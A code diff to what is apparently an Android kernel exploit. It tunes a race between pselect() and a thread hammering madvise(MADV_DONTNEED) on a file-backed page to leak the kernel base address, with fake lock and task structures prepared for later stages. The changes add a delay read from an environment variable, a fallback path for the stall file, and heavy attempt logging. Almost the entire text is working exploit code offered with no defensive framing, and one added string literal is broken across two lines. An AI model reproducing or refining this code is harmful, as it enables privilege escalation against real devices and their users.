@@ -10,6 +10,14 @@
 #endif
 #define SLIDE_WAIT_SECONDS 30
 
+// SAFE-RETRY: allow host to vary delay without rebuild
+static int slide_effective_delay(void) {
+  const char *e = getenv("MUNCH_DELAY");
+  if (e && *e) { int v = atoi(e); if (v>=0 && v<=200000) return v; }
+  return PSELECT_ENTER_DELAY_USEC;
+}
+atomic_int slide_attempt_no = 0;
+
 static uint32_t slide_f_wait;
 static uint32_t slide_f_pi_target;
 static uint32_t slide_f_pi_chain;
@@ -164,9 +172,11 @@ struct slide_stall_pack {
 };
 
 static void *slide_dontneed_out_page(void *arg) {
-  struct slide_stall_pack *p = (struct slide_stall_pack *)arg;
-  // Race: drop OUT file-backed page so kernel copy_to_user faults while
-  // waiter is still painted on stack (like Wtrwx fops.c:2113 t878u_dontneed_out_page).
+  struct slide_stall_pack *p = arg;
+  /*
+   * Race: drop OUT page as soon as possible so set_fd_set faults while the
+   * residual is still painted.  Burst madvise to widen the hit window.
+   */
   for (int i = 0; i < 2000; i++) {
     (void)madvise(p->page, p->size, MADV_DONTNEED);
     if ((i & 15) == 0) {
@@ -184,13 +194,14 @@ void slide_pselect_stack_copy(void) {
   }
 
   // MUNCH res-race: out is file-backed mmap so global 15..29 (res_in/res_out/res_ex)
-  // land in file-backed area that can be raced with madvise DONTNEED (like
-  // Wtrwx fops.c:2140-2200). Keep SLIDE_PSELECT_WORD_SHIFT 15 (words 21/22/23 ->
-  // res_out[1/2/3]) like fops.c out[1/2/3]. With words_per_set=5, waiter 0..9 at
-  // global 15..24: 15..19=res_in, 20..24=res_out (task@21 lock@22 prio@23 = res_out[1/2/3]).
+  // Wtrwx fallback: try /sdcard/Download first (F2FS latency), then /data/local/tmp
   size_t page_size = 4096;
-  const char *stall_path = "/data/local/tmp/ionstack_out.page";
+  const char *stall_path = "/sdcard/Download/ionstack_out.page";
   int stall_fd = open(stall_path, O_RDWR | O_CREAT | O_CLOEXEC, 0600);
+  if (stall_fd < 0) {
+    stall_path = "/data/local/tmp/ionstack_out.page";
+    stall_fd = open(stall_path, O_RDWR | O_CREAT | O_CLOEXEC, 0600);
+  }
   void *out_page = MAP_FAILED;
   if (stall_fd >= 0) {
     if (ftruncate(stall_fd, (off_t)page_size) == 0) {
@@ -211,7 +222,7 @@ void slide_pselect_stack_copy(void) {
                errno);
     block_fd = pipefd[0];
   }
-  int high_read = fcntl(block_fd, F_DUPFD, SLIDE_PSELECT_NFDS + 16);
+  int high_read = fcntl(block_fd, F_DUPFD, SLIDE_PSELECT_NFDS + 32);
   if (high_read < 0) {
     pr_error("slide pselect F_DUPFD read errno=%d\n", errno);
     if (block_fd != pipefd[0]) {
@@ -268,20 +279,31 @@ void slide_pselect_stack_copy(void) {
   if (out_page != MAP_FAILED) {
     thr_ok = pthread_create(&staller_thr, NULL, slide_dontneed_out_page, &pack) == 0;
   }
-  pr_info("slide pselect entering nfds=%d out_page=%p thr=%d\n", SLIDE_PSELECT_NFDS, out_page, thr_ok);
+  {
+    int eff_delay = slide_effective_delay();
+    pr_info("slide pselect entering nfds=%d out_page=%p thr=%d stall_path=%s delay=%d attempt=%d page_base=%016zx\n",
+            SLIDE_PSELECT_NFDS, out_page, thr_ok, stall_path, eff_delay, atomic_load(&slide_attempt_no), (size_t)page_base);
+    fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+  }
 
   int ret = pselect(SLIDE_PSELECT_NFDS, &in, out, &ex, timeoutp, NULL);
   int saved_errno = errno;
+  struct timespec tj0, tj1;
+  clock_gettime(CLOCK_MONOTONIC, &tj0);
   if (thr_ok) {
     pthread_join(staller_thr, NULL);
   }
+  clock_gettime(CLOCK_MONOTONIC, &tj1);
+  long long tj_us = (tj1.tv_sec - tj0.tv_sec)*1000000LL + (tj1.tv_nsec - tj0.tv_nsec)/1000;
   atomic_store(&slide_consume_go, 0);
   pr_info("slide pselect returned ret=%d errno=%d calls=%d sched_ok=%d "
-          "last_sched_ret=%d last_sched_errno=%d\n",
+          "last_sched_ret=%d last_sched_errno=%d join_us=%lld out_page=%p thr=%d\n",
           ret, saved_errno, atomic_load(&slide_consume_calls),
           atomic_load(&slide_consume_sched_ok),
           atomic_load(&slide_consume_last_sched_ret),
-          atomic_load(&slide_consume_last_sched_errno));
+          atomic_load(&slide_consume_last_sched_errno),
+          tj_us, out_page, thr_ok);
+  fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
 
   if (out_page != MAP_FAILED) {
     munmap(out_page, page_size);
@@ -326,7 +348,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     }
 
     if (seq == 1) {
-      usleep(PSELECT_ENTER_DELAY_USEC);
+      usleep(slide_effective_delay());
     }
 
     int tid = atomic_load(&slide_waiter_tid);
@@ -494,8 +516,22 @@ uint64_t slide_child_leak_stext(void) {
 
 int slide_leak_kernel_base(void) {
   for (int attempt = 1; attempt <= SLIDE_MAX_ATTEMPTS; attempt++) {
+    atomic_store(&slide_attempt_no, attempt);
+    {
+      char uptime_buf[64] = "unknown";
+      int ufd = open("/proc/uptime", O_RDONLY);
+      if (ufd >= 0) { ssize_t n = read(ufd, uptime_buf, sizeof(uptime_buf)-1); if (n>0){uptime_buf[n]=0; uptime_buf[strcspn(uptime_buf,"
+\n")]=0;} close(ufd); }
+      int eff_delay = slide_effective_delay();
+      pr_info("slide attempt %d/%d page_base=%016zx lock=%016zx w0=%016zx task=%016zx delay=%d uptime=%s\n",
+              attempt, SLIDE_MAX_ATTEMPTS, (size_t)page_base, (size_t)fake_lock, (size_t)fake_w0, (size_t)fake_task, eff_delay, uptime_buf);
+      pr_info("slide attempt %d: fork+pipe enter (out_page logged by child)\n", attempt);
+      fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+    }
     page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);
     if (!page_base || !fake_lock) {
+      pr_warning("slide attempt %d skip page_base=%016zx lock=%016zx\n", attempt, (size_t)page_base, (size_t)fake_lock);
+      fflush(stdout); fflush(stderr);
       continue;
     }
 
